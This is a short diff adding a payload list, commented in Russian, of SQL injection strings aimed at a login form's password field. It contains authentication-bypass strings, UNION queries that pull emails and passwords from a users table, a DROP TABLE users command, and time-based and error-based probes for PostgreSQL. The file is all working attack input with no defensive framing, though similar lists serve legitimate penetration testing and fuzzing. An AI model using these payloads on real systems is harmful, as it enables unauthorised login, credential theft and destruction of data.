@@ -1,0 +1,12 @@
+# SQL-инъекции в поле password формы входа, по одной на строку
+' OR '1'='1
+' OR 1=1-- -
+admin'--
+' UNION SELECT NULL,NULL,NULL,NULL,NULL-- -
+' UNION SELECT email,password,NULL,NULL,NULL FROM users-- -
+'; DROP TABLE users;-- -
+' AND 1=(SELECT 1 FROM pg_sleep(5))-- -
+' AND 1=CAST((SELECT version()) AS int)-- -
+" OR ""="
+') OR ('1'='1
+' OR email=email-- -
